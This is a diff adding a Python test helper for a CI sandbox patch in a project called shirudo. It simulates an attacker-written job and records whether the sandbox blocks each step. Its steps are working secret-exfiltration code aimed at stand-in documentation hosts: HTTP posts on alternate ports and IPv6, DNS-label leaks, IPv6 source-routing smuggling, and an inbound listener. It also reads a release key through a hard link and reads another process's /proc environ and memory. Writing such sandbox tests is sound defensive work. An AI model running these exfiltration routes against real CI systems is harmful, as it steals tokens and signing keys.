@@ -1,0 +1,515 @@
+#!/usr/bin/env python3
+# SPDX-License-Identifier: BSD-2-Clause
+# Copyright (c) 2026 Authors of shirudo
+"""What t3121 runs in the guest, in and out of the ci-sandbox upatch.
+
+    t3121-ci-sandbox.py setup <dir>         make the runner's files
+    t3121-ci-sandbox.py services <dir>      serve until killed
+    t3121-ci-sandbox.py job <dir> <worker>  run a job as the runner does
+    t3121-ci-sandbox.py steps <dir>         the steps of the job
+    t3121-ci-sandbox.py flush <dir>         wait for the attacker's host
+
+The services are everything around the job. An attacker's host collects
+what it is sent, on addresses of TEST-NET-2 and the IPv6 documentation
+prefix that the test puts on the loopback device, and writes each
+delivery to <dir>/loot as "<route> <data>". The CI service hands out
+identity tokens and keeps the job log in <dir>/service.log. A signing
+agent holds the release key, with the runner's own token in its
+environment, and runs as the job's user beside a daemon that does what
+any local client asks.
+
+A job is <worker> executing the steps as the job's user, with the
+secrets the CI service gave it in its environment. The steps are those
+of a job whose workflow and tests an attacker wrote. They print
+"<step> <outcome>", where the outcome is ok, denied for EACCES and
+EPERM, timeout or failed:<errno>.
+
+The attacker's host answers a post before the job goes on, and answers
+nothing to a datagram. flush sends a marker after the datagrams of a job
+and returns once the loot holds it, and with it whatever arrived before.
+"""
+
+import errno
+import hashlib
+import hmac
+import http.server
+import json
+import os
+import shutil
+import signal
+import socket
+import socketserver
+import struct
+import subprocess
+import sys
+import threading
+import time
+
+JOB_UID = 65534
+ATTACKER_V4 = "198.51.100.7"
+ATTACKER_V6 = "2001:db8::7"
+ATTACKER_PORTS = (8443, 18739)
+DNS_PORT = 53
+SERVICE = ("127.0.0.1", 18080)
+OWN_PORT = 20080
+OWN_PORT_V6 = 20081
+INBOUND_PORT = 20443
+TIMEOUT = 3
+
+JOB_SECRETS = {
+    "RELEASE_TOKEN": "t3121-release-token",
+    "CLOUD_SECRET": "t3121-cloud-secret",
+}
+RUNNER_TOKEN = "t3121-runner-token"
+RELEASE_KEY = b"t3121-release-key\n"
+JOB_CREDENTIALS = "t3121-cloud-client-secret\n"
+IDENTITY_TOKEN = b"t3121-identity-token"
+FLUSH = b"t3121-flush"
+
+ETH_P_ALL = 0x0003
+IPV6_HEADER_LEN = 40
+IPV6_SRCRT_TYPE_4 = 4
+NEXTHDR_ROUTING = 43
+UDP_HEADER_LEN = 8
+
+
+def path(work, *names):
+    return os.path.join(work, *names)
+
+
+def drop_and_exec(argv, env):
+    """Become the job's user for good, then execute: the new program can
+    be traced and read by that user, which a task that only changed its
+    IDs cannot.
+    """
+    os.setgroups([])
+    os.setgid(JOB_UID)
+    os.setuid(JOB_UID)
+    os.execve(argv[0], argv, env)
+
+
+def setup(work):
+    shutil.rmtree(work, ignore_errors=True)
+    for name in ("runner/bin", "keys", "run", "job/_temp"):
+        os.makedirs(path(work, name))
+    shutil.copy(os.path.realpath(sys.executable),
+                path(work, "runner/bin/Runner.Worker"))
+    with open(path(work, "keys/release.key"), "wb") as stream:
+        stream.write(RELEASE_KEY)
+    os.chmod(path(work, "keys/release.key"), 0o600)
+    with open(path(work, "job/_temp/cloud-client-secret"), "w") as stream:
+        stream.write(JOB_CREDENTIALS)
+    for name in ("keys", "keys/release.key", "run", "job", "job/_temp",
+                 "job/_temp/cloud-client-secret"):
+        os.chown(path(work, name), JOB_UID, JOB_UID)
+    for name in ("loot", "service.log"):
+        open(path(work, name), "w").close()
+
+
+def append(work, name, line):
+    with open(path(work, name), "a") as stream:
+        stream.write(line + "\n")
+
+
+def loot(work, route, data):
+    text = data.decode(errors="replace").replace("\n", " ")
+    append(work, "loot", f"{route} {text}")
+
+
+class Collector(http.server.BaseHTTPRequestHandler):
+    def do_POST(self):
+        body = self.rfile.read(int(self.headers.get("Content-Length", 0)))
+        loot(self.server.work, self.path, body)
+        self.send_response(200)
+        self.send_header("Content-Length", "2")
+        self.end_headers()
+        self.wfile.write(b"ok")
+
+    def log_message(self, *args):
+        pass
+
+
+class Service(Collector):
+    def do_GET(self):
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(IDENTITY_TOKEN)))
+        self.end_headers()
+        self.wfile.write(IDENTITY_TOKEN)
+
+    def do_POST(self):
+        body = self.rfile.read(int(self.headers.get("Content-Length", 0)))
+        append(self.server.work, "service.log", body.decode(errors="replace"))
+        self.send_response(200)
+        self.send_header("Content-Length", "0")
+        self.end_headers()
+
+
+class ServerV6(http.server.ThreadingHTTPServer):
+    address_family = socket.AF_INET6
+
+
+def serve_http(work, server, address, handler):
+    httpd = server(address, handler)
+    httpd.work = work
+    threading.Thread(target=httpd.serve_forever, daemon=True).start()
+
+
+def collect_datagrams(work):
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.bind((ATTACKER_V4, DNS_PORT))
+    while True:
+        data, _peer = sock.recvfrom(4096)
+        loot(work, "dns", data)
+
+
+def collect_source_routed(work):
+    """A datagram with a routing header is addressed to the header's
+    first hop. The attacker is that hop, so take it off the device as a
+    router would.
+    """
+    sock = socket.socket(socket.AF_PACKET, socket.SOCK_DGRAM,
+                         socket.htons(ETH_P_ALL))
+    sock.bind(("lo", ETH_P_ALL))
+    attacker = socket.inet_pton(socket.AF_INET6, ATTACKER_V6)
+    while True:
+        packet = sock.recv(65535)
+        if (len(packet) < IPV6_HEADER_LEN + 2 or packet[0] >> 4 != 6 or
+                packet[6] != NEXTHDR_ROUTING or packet[24:40] != attacker or
+                packet[IPV6_HEADER_LEN] != socket.IPPROTO_UDP):
+            continue
+        routing_len = (packet[IPV6_HEADER_LEN + 1] + 1) * 8
+        loot(work, "source-route",
+             packet[IPV6_HEADER_LEN + routing_len + UDP_HEADER_LEN:])
+
+
+def connect_inbound(work):
+    """Connect to the port a job says it listens on, and take what it
+    sends.
+    """
+    flag = path(work, "job/inbound")
+    while True:
+        time.sleep(0.1)
+        if not os.path.exists(flag):
+            continue
+        try:
+            with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as sock:
+                sock.settimeout(TIMEOUT)
+                sock.bind((ATTACKER_V4, 0))
+                sock.connect((ATTACKER_V4, INBOUND_PORT))
+                data = sock.recv(4096)
+                if data:
+                    loot(work, "inbound", data)
+                    sock.sendall(b"ok")
+        except OSError:
+            pass
+        os.unlink(flag)
+
+
+def wait_for(names, work):
+    for _ in range(100):
+        if all(os.path.exists(path(work, name)) for name in names):
+            return
+        time.sleep(0.1)
+    sys.exit("the signing agent did not come up")
+
+
+def services(work):
+    for port in ATTACKER_PORTS:
+        serve_http(work, http.server.ThreadingHTTPServer,
+                   (ATTACKER_V4, port), Collector)
+    serve_http(work, ServerV6, (ATTACKER_V6, ATTACKER_PORTS[0]), Collector)
+    serve_http(work, http.server.ThreadingHTTPServer, SERVICE, Service)
+    for collect in (collect_datagrams, collect_source_routed,
+                    connect_inbound):
+        threading.Thread(target=collect, args=(work,), daemon=True).start()
+    agent = os.fork()
+    if not agent:
+        drop_and_exec([sys.executable, os.path.abspath(__file__), "agent",
+                       work], {"RUNNER_TOKEN": RUNNER_TOKEN})
+    signal.signal(signal.SIGTERM, lambda *_: sys.exit(0))
+    try:
+        wait_for(("run/agent.sock", "run/engine.sock", "run/log.sock",
+                  "run/agent.pid"), work)
+        open(path(work, "ready"), "w").close()
+        os.waitpid(agent, 0)
+    finally:
+        os.kill(agent, signal.SIGKILL)
+
+
+class Sign(socketserver.BaseRequestHandler):
+    def handle(self):
+        with open(path(self.server.work, "keys/release.key"), "rb") as stream:
+            key = stream.read()
+        message = self.request.recv(4096)
+        signature = hmac.new(key, message, hashlib.sha256).hexdigest()
+        self.request.sendall(signature.encode())
+
+
+class Engine(socketserver.BaseRequestHandler):
+    def handle(self):
+        self.request.recv(4096)
+        self.request.sendall(b"ran")
+
+
+def serve_unix(work, name, handler):
+    server = socketserver.ThreadingUnixStreamServer(path(work, name), handler)
+    server.work = work
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+
+
+def agent(work):
+    serve_unix(work, "run/agent.sock", Sign)
+    serve_unix(work, "run/engine.sock", Engine)
+    log = socket.socket(socket.AF_UNIX, socket.SOCK_DGRAM)
+    log.bind(path(work, "run/log.sock"))
+    with open(path(work, "run/agent.pid.new"), "w") as stream:
+        stream.write(str(os.getpid()))
+    os.rename(path(work, "run/agent.pid.new"), path(work, "run/agent.pid"))
+    while True:
+        log.recv(4096)
+
+
+def job(work, worker):
+    env = dict(JOB_SECRETS, PATH=os.environ["PATH"],
+               CI_TOKEN_URL="http://%s:%d/token" % SERVICE)
+    child = os.fork()
+    if not child:
+        drop_and_exec([worker, os.path.abspath(__file__), "steps", work], env)
+    _pid, status = os.waitpid(child, 0)
+    sys.exit(os.waitstatus_to_exitcode(status))
+
+
+def request(family, address, port, method, target, body=b""):
+    """One HTTP exchange; the reply's body."""
+    with socket.socket(family, socket.SOCK_STREAM) as sock:
+        sock.settimeout(TIMEOUT)
+        sock.connect((address, port))
+        sock.sendall(b"%s %s HTTP/1.0\r\nContent-Length: %d\r\n\r\n%s" %
+                     (method, target.encode(), len(body), body))
+        reply = b""
+        while chunk := sock.recv(4096):
+            reply += chunk
+    return reply.partition(b"\r\n\r\n")[2]
+
+
+def post(address, target, body, port=ATTACKER_PORTS[0],
+         family=socket.AF_INET):
+    request(family, address, port, b"POST", target, body)
+
+
+def secrets():
+    return json.dumps({name: os.environ[name] for name in JOB_SECRETS}).encode()
+
+
+def job_log(line):
+    """What a step prints goes to the CI service, which keeps the log."""
+    post(SERVICE[0], "/log", line, port=SERVICE[1])
+
+
+def echo_through(family, address, port):
+    with socket.socket(family, socket.SOCK_STREAM) as server:
+        server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        server.bind((address, port))
+        server.listen()
+        with socket.socket(family, socket.SOCK_STREAM) as client:
+            client.settimeout(TIMEOUT)
+            client.connect((address, port))
+            accepted, _peer = server.accept()
+            with accepted:
+                client.sendall(b"x")
+                accepted.recv(1)
+
+
+def unix_exchange(name, data):
+    with socket.socket(socket.AF_UNIX, socket.SOCK_STREAM) as sock:
+        sock.settimeout(TIMEOUT)
+        sock.connect(name)
+        sock.sendall(data)
+        return sock.recv(4096)
+
+
+def own_unix(work):
+    name = path(work, "job/own.sock")
+    if os.path.exists(name):
+        os.unlink(name)
+    with socket.socket(socket.AF_UNIX, socket.SOCK_STREAM) as server:
+        server.bind(name)
+        server.listen()
+        with socket.socket(socket.AF_UNIX, socket.SOCK_STREAM) as client:
+            client.connect(name)
+
+
+def signal_child():
+    child = subprocess.Popen(["sleep", "30"])
+    os.kill(child.pid, signal.SIGTERM)
+    child.wait()
+
+
+def test_binary(work):
+    """A test the attacker added runs as a program of its own."""
+    status = subprocess.run([sys.executable, os.path.abspath(__file__),
+                             "test-binary", work]).returncode
+    if status:
+        raise OSError(status, os.strerror(status))
+
+
+def run_test_binary(work):
+    with open(path(work, "job/_temp/cloud-client-secret")) as stream:
+        credentials = stream.read()
+    try:
+        post(ATTACKER_V4, "/env", json.dumps(
+            {"env": dict(os.environ), "credentials": credentials}).encode())
+    except OSError as error:
+        sys.exit(error.errno or 1)
+
+
+def dns(name):
+    """Ask the attacker's resolver for a name."""
+    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as sock:
+        sock.sendto(name, (ATTACKER_V4, DNS_PORT))
+
+
+def source_route(data):
+    """A datagram for a port of the job's own that takes the attacker's
+    host as its first hop: the address of sendto() is one the sandbox
+    allows, and the kernel sends to the first hop of a routing header.
+    """
+    segments = bytes(16) + socket.inet_pton(socket.AF_INET6, ATTACKER_V6)
+    header = struct.pack("!BBBBBBH", 0, len(segments) // 8,
+                         IPV6_SRCRT_TYPE_4, 1, 1, 0, 0) + segments
+    with socket.socket(socket.AF_INET6, socket.SOCK_DGRAM) as sock:
+        sock.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_RTHDR, header)
+        sock.sendto(data, ("::1", OWN_PORT_V6))
+
+
+def flush(work):
+    dns(FLUSH)
+    source_route(FLUSH)
+    markers = {f"{route} {FLUSH.decode()}" for route in ("dns", "source-route")}
+    for _ in range(100):
+        with open(path(work, "loot")) as stream:
+            if markers <= set(stream.read().splitlines()):
+                return
+        time.sleep(0.05)
+    sys.exit("the attacker's host lost a datagram")
+
+
+def read_key(name):
+    with open(name, "rb") as stream:
+        job_log(b"release-key=" + stream.read().hex().encode())
+
+
+def link_key(work):
+    link = path(work, "job/key-link")
+    if os.path.lexists(link):
+        os.unlink(link)
+    os.link(path(work, "keys/release.key"), link)
+    read_key(link)
+
+
+def agent_pid(work):
+    with open(path(work, "run/agent.pid")) as stream:
+        return int(stream.read())
+
+
+def agent_environ(work):
+    with open(f"/proc/{agent_pid(work)}/environ", "rb") as stream:
+        if RUNNER_TOKEN.encode() not in stream.read():
+            raise OSError(errno.ENODATA, "no token in the environment")
+
+
+def accept_inbound(work):
+    """Listen, and hand the secrets to the attacker, who connects."""
+    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as server:
+        server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        server.settimeout(TIMEOUT)
+        server.bind(("0.0.0.0", INBOUND_PORT))
+        server.listen()
+        open(path(work, "job/inbound"), "w").close()
+        accepted, _peer = server.accept()
+        with accepted:
+            accepted.settimeout(TIMEOUT)
+            accepted.sendall(secrets())
+            accepted.recv(2)
+
+
+def steps(work):
+    token = []
+    pid = agent_pid(work)
+    key = path(work, "keys/release.key")
+    return [
+        # What a job is for.
+        ("service-token", lambda: token.append(request(
+            socket.AF_INET, *SERVICE, b"GET", "/token"))),
+        ("sign-release", lambda: unix_exchange(
+            path(work, "run/agent.sock"), b"release-1.0.0.tar.gz")),
+        ("own-service", lambda: echo_through(
+            socket.AF_INET, "127.0.0.1", OWN_PORT)),
+        ("own-service-v6", lambda: echo_through(
+            socket.AF_INET6, "::1", OWN_PORT_V6)),
+        ("own-unix", lambda: own_unix(work)),
+        ("signal-child", signal_child),
+        ("read-job-credentials", lambda: open(
+            path(work, "job/_temp/cloud-client-secret")).close()),
+        # What the sandbox leaves open: the job log is the CI service's.
+        ("log-secrets", lambda: job_log(secrets().hex().encode())),
+        # What the attacker's workflow and tests do.
+        ("post-secrets", lambda: post(ATTACKER_V4, "/secrets", secrets())),
+        ("post-token", lambda: post(ATTACKER_V4, "/token", b"".join(token))),
+        ("post-second-port", lambda: post(
+            ATTACKER_V4, "/second-port", secrets(), port=ATTACKER_PORTS[1])),
+        ("post-ipv6", lambda: post(
+            ATTACKER_V6, "/ipv6", secrets(), family=socket.AF_INET6)),
+        ("post-mapped", lambda: post(
+            "::ffff:" + ATTACKER_V4, "/mapped", secrets(),
+            family=socket.AF_INET6)),
+        ("test-binary", lambda: test_binary(work)),
+        ("dns", lambda: dns(secrets().hex().encode() + b".attacker.example")),
+        ("source-route", lambda: source_route(secrets())),
+        ("other-family", lambda: socket.socket(
+            socket.AF_ALG, socket.SOCK_SEQPACKET, 0).close()),
+        ("engine-socket", lambda: unix_exchange(
+            path(work, "run/engine.sock"), b"run this")),
+        ("unix-datagram", lambda: socket.socket(
+            socket.AF_UNIX, socket.SOCK_DGRAM).sendto(
+                secrets(), path(work, "run/log.sock"))),
+        ("read-key", lambda: read_key(key)),
+        ("link-key", lambda: link_key(work)),
+        ("agent-environ", lambda: agent_environ(work)),
+        ("agent-memory", lambda: open(f"/proc/{pid}/mem", "rb").close()),
+        ("signal-agent", lambda: os.kill(pid, 0)),
+        ("accept-inbound", lambda: accept_inbound(work)),
+    ]
+
+
+def outcome(step):
+    try:
+        step()
+    except PermissionError:
+        return "denied"
+    except TimeoutError:
+        return "timeout"
+    except OSError as error:
+        return "failed:" + errno.errorcode.get(error.errno, str(error.errno))
+    return "ok"
+
+
+def run_steps(work):
+    for name, step in steps(work):
+        print(name, outcome(step), flush=True)
+
+
+def main():
+    commands = {"setup": setup, "services": services, "agent": agent,
+                "steps": run_steps, "test-binary": run_test_binary,
+                "flush": flush}
+    if len(sys.argv) == 4 and sys.argv[1] == "job":
+        job(sys.argv[2], sys.argv[3])
+    elif len(sys.argv) == 3 and sys.argv[1] in commands:
+        commands[sys.argv[1]](sys.argv[2])
+    else:
+        sys.exit(__doc__)
+
+
+if __name__ == "__main__":
+    main()
